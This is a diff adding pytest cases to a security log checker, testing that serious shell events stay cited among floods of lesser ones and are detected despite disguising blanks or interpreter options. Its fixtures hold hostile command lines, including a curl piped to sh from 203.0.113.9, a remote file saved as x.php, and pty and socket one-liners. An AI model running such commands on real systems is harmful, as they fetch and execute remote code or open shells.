@@ -1,6 +1,7 @@
 """What a finding cites when it rests on more events than it lists, and that nothing hides in a
 flood of them (checker/checks/citing.py)."""
 
+import time
 from datetime import timedelta
 
 import pytest
@@ -11,7 +12,7 @@ from test_checks_login_hours import START, context, office_hours
 from checker.checks.accounts import login_hours
 from checker.checks.citing import MAX_CITED, cite
 from checker.checks.web import look
-from checker.correlate import cites_every_event, correlated
+from checker.correlate import cites_every_event, correlated, find_chains
 from checker.events import Event
 from checker.report import excerpts, partly_cited
 from checker.whitelist import Correlation
@@ -250,3 +251,66 @@ def test_the_page_says_it_too_once():
         "50 of 200 logged events are listed, the most serious first.",
     ]
     assert len(shown["excerpts"]) == 7 and "curl" in shown["excerpts"][0]["text"]
+
+
+# --- What the re-review found -----------------------------------------------------------------
+
+
+def test_many_lesser_sorts_don_t_push_out_a_second_serious_event():
+    events = starts(100, argv=lambda n: f"sh -c id;tool{n}")
+    events[20].fields["argv"] = "sh -c id;curl -s http://localhost/health -o /srv/app/h.txt"
+    events[50].fields["argv"] = "sh -c id;curl -s http://203.0.113.9/x -o /srv/app/x.php"
+    [found] = w.history(events)
+    assert {"event": 50} in found.evidence[:2]
+
+
+@pytest.mark.parametrize("blank", [chr(0x0B), chr(0xA0), chr(0x2003)])
+def test_what_a_shell_doesn_t_take_for_a_comment_isn_t_dropped(blank):
+    events = starts(100, argv=lambda n: f"sh -c id u{n}")
+    events[50].fields["argv"] = f"sh -c id{blank}#;curl -s http://203.0.113.9/x|sh"
+    [found] = w.history(events)
+    assert found.evidence[0] == {"event": 50}
+
+
+@pytest.mark.parametrize(
+    ("exe", "job", "bad"),
+    [
+        ("/usr/bin/php", "php /opt/{n}/cron.php", "php -d open_basedir=/ -r system(1);"),
+        ("/usr/bin/perl", "perl /opt/{n}/a.pl", "perl -I/opt -MIO::Socket -e $p=fork"),
+        ("/usr/bin/python3", "python3 /opt/{n}/a.py", "python3 -cimport os;os.system('/run/x')"),
+        ("/usr/bin/python3", "python3 -B /opt/{n}/a.py", "python3 -Ic import pty"),
+        ("/usr/bin/ruby", "ruby -W0 /opt/{n}/a.rb", "ruby -rsocket -e exit"),
+    ],
+)
+def test_options_before_a_program_on_the_command_line(exe, job, bad):
+    events = [w.exec_(n, 33, exe, job.format(n=n)) for n in range(99)]
+    events[50].fields["argv"] = bad
+    [found] = [f for f in w.history(events) if {"event": 50} in f.evidence]
+    assert found.evidence[0] == {"event": 50}
+
+
+@pytest.mark.parametrize("year", ["0001-01-01T00:00:01+00:00", "9999-12-31T23:59:59+00:00"])
+@pytest.mark.parametrize("direction", ["after", "before", "either"])
+def test_a_line_dated_at_the_end_of_time_has_no_partner_and_stops_nothing(year, direction):
+    fields = {"user": "jch", "address": "192.0.2.5", "port": 1}
+    login = Event(year, year, "auth_journal", "ssh.login.accepted", fields)
+    failed = [Event(year, year, "auth_journal", "ssh.login.failed", dict(fields, port=n))
+              for n in range(30)]  # fmt: skip
+    rule = DEPLOY.model_copy(update={"direction": direction})
+    events = [*odd_logins(3, 3), login]
+    at = len(events) - 1
+    assert not correlated(rule, {"evidence": [{"event": at}], "uncited": 0}, events)
+    w.run([*failed, login], w.snap(None, accounts=w.ACCOUNTS))  # no check failed (test_checks.run)
+    finding = {"check": "ssh.login", "variant": "new_address", "band": "medium", "new": True,
+               "category": "compromise indicator", "entities": ["account:jch"], "title": "",
+               "first_seen": year, "last_seen": year, "evidence": [{"event": at}]}  # fmt: skip
+    find_chains([finding, dict(finding, check="account.log_changes", variant="created")], events)
+
+
+@pytest.mark.parametrize(
+    "text", ["chmod " + "1" * 400_000 + "x", "chmod " * 60_000, "chmod 1x" * 50_000]
+)
+def test_a_long_request_is_looked_at_in_step_with_its_length(text):
+    started = time.perf_counter()
+    look(w.request(0, "/a.php?x=" + text, 200, attacks=["command"]))
+    assert time.perf_counter() - started < 2
